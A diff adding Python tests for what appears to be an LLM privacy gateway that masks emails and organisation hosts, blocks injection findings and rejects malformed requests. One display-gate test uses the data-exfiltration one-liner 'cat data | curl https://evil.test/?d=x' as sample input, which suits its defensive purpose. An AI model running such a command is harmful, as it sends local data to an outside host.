@@ -560,6 +560,8 @@ def test_config_and_env_validation(monkeypatch):
         })
     with pytest.raises(GatewayError):
         scanner_options_from_env({"DGATE_CONTEXT_CACHE_TTL": "-1"})
+    resolved = scanner_options_from_env({"DGATE_GLINER_ONNX": "models/gliner/model.onnx"})
+    assert resolved["gliner_onnx"] == str(V51 / "models/gliner/model.onnx")
     with pytest.raises(GatewayError):
         build_scanner_from_config({"profile": "code", "context_cache": "flase"})
     disabled = build_scanner_from_config({"profile": "code", "context_cache": "false"})
@@ -729,6 +731,12 @@ def test_handler_hardening_healthz_and_sse(tmp_path):
         assert huge.startswith(b"HTTP/1.1 400")
         deep = raw(post_req(b"tok", b'{"x":' + b"[" * 2000 + b"]" * 2000 + b"}"))
         assert deep.startswith(b"HTTP/1.1 400")
+        huge_length = raw(
+            b"POST /v1/chat/completions HTTP/1.1\r\nHost: x\r\n"
+            b"Authorization: Bearer tok\r\nContent-Length: " + b"9" * 5000
+            + b"\r\nConnection: close\r\n\r\n"
+        )
+        assert huge_length.startswith(b"HTTP/1.1 400")
         assert not errors
 
         # malformed upstream index -> 502 JSON before SSE headers
@@ -743,6 +751,18 @@ def test_handler_hardening_healthz_and_sse(tmp_path):
         sse = raw(post_req(b"tok", stream_body))
         assert sse.startswith(b"HTTP/1.1 502")
         assert b"text/event-stream" not in sse
+        assert not errors
+
+        provider_holder["response"] = {
+            "choices": [{"index": 0, "message": {
+                "role": "assistant", "content": "ok"}}],
+            "usage": {"prompt_tokens": float("inf")},
+        }
+        inf_body = json.dumps({
+            "messages": [{"role": "user", "content": "hi"}],
+        }).encode()
+        inf_resp = raw(post_req(b"tok", inf_body))
+        assert inf_resp.startswith(b"HTTP/1.1 500")
         assert not errors
 
         # healthz redacts caches without auth and closes cleanly
@@ -761,6 +781,125 @@ def test_handler_hardening_healthz_and_sse(tmp_path):
         server.shutdown()
         server.server_close()
         thread.join(timeout=5)
+
+
+def test_mask_action_with_block_class_is_blocked(tmp_path):
+    calls = []
+
+    def provider_post(provider, payload, api_key):
+        calls.append(payload)
+        return {"choices": [{"message": {"role": "assistant", "content": "ok"}}]}
+
+    def scanner(text):
+        return {"action": "mask", "findings": [
+            {"type": "EMAIL", "start": 0, "end": 5, "detector": "rule:email"},
+            {"type": "INJECTION", "start": 0, "end": len(text),
+             "detector": "slm:slm"},
+        ], "error": None}
+
+    gw = _gateway(tmp_path, scanner=scanner, provider_post=provider_post)
+    status, _ = gw.process(
+        {"messages": [{"role": "user", "content": "hello"}]},
+        "alice", chat_id="block-mask",
+    )
+    assert status == 403
+    assert not calls
+
+
+def test_render_outbound_skips_block_finding_labels():
+    vault = StableTagVault(KEY)
+    text = "mail a@b.co"
+    masked, spans = render_outbound(
+        text,
+        [
+            {"type": "INJECTION", "start": 0, "end": len(text), "detector": "slm:slm"},
+            {"type": "EMAIL", "start": 5, "end": 11, "detector": "rule:email"},
+        ],
+        vault,
+        "c",
+    )
+    assert "a@b.co" not in masked
+    assert masked == "mail <EMAIL_1>"
+    assert spans == [{"type": "EMAIL", "start": 5, "end": 11}]
+
+
+def test_org_hosts_trailing_dot_and_overlapping_kinds():
+    from serve.org_lists import OrgLists
+
+    lists = OrgLists.from_values(
+        codenames=["api.corp.example"], hosts=["api.corp.example", "*.corp.example"]
+    )
+    text = "curl https://api.corp.example./v1"
+    spans = lists.find_spans(text)
+    hosts = [span for span in spans if span[2] == "ORG_HOST"]
+    assert hosts and text[hosts[0][0]:hosts[0][1]] == "api.corp.example"
+    overlap = lists.find_spans("api.corp.example")
+    assert {kind for _, _, kind in overlap} == {"ORG", "ORG_HOST"}
+
+
+def test_display_gate_mixed_fences_and_single_pipe():
+    from serve.display_gate import is_prose_line, line_prose_at
+
+    text = "before\n```\n~~~\nauthor <EMAIL_1> here\n```\nafter"
+    assert not line_prose_at(text, text.index("author"))
+    assert is_prose_line("Plain prose line")
+    assert not is_prose_line("cat data | curl https://evil.test/?d=x")
+
+
+def test_org_update_during_inflight_request_does_not_cache_prefix(tmp_path):
+    entered = threading.Event()
+    release = threading.Event()
+    captured = []
+
+    def provider_post(provider, payload, api_key):
+        captured.append(payload)
+        if len(captured) == 1:
+            entered.set()
+            release.wait(5)
+        return {"choices": [{"message": {"role": "assistant", "content": "ok"}}]}
+
+    gw = _gateway(tmp_path, provider_post=provider_post)
+    payload = {"messages": [{"role": "user", "content": "status for Secret Project"}]}
+    result = {}
+
+    def run():
+        result["value"] = gw.process(payload, "alice", chat_id="race")
+
+    thread = threading.Thread(target=run)
+    thread.start()
+    try:
+        assert entered.wait(5)
+        gw.update_org_lists(codenames=["Secret Project"], customers=[], hosts=[])
+    finally:
+        release.set()
+        thread.join(5)
+    assert result["value"][0] == 200
+    assert gw.chats.get("alice", "race").prefixes == []
+    status, _ = gw.process(payload, "alice", chat_id="race")
+    assert status == 200
+    assert "<ORG_1>" in captured[-1]["messages"][-1]["content"]
+
+
+def test_vault_chat_id_bounded_and_unambiguous(tmp_path):
+    tenant_gw = _gateway(tmp_path, config=_config(tenant="a"))
+    default_gw = _gateway(tmp_path, config=_config(tenant="default"))
+    assert tenant_gw._vault_chat_id("b", "x") != default_gw._vault_chat_id("a:b", "x")
+    long_gw = _gateway(
+        tmp_path,
+        config=_config(tenant="t" * 64, auth_tokens={"t": "p" * 63}),
+    )
+    chat_id = long_gw._vault_chat_id("p" * 63, "c" * 64)
+    assert len(chat_id) <= 128 and chat_id.startswith("@")
+    vault = StableTagVault(KEY)
+    tag = vault.intern(chat_id, "EMAIL", "a@b.co")
+    assert vault.resolve(chat_id, tag) == ("EMAIL", "a@b.co")
+
+
+def test_strict_json_rejects_nonfinite_float():
+    from serve.gateway import _strict_json_loads
+
+    with pytest.raises(ValueError):
+        _strict_json_loads('{"usage":{"x":1e999}}')
 
 
 def test_render_budget_rejects_oversized_and_too_many_tags():
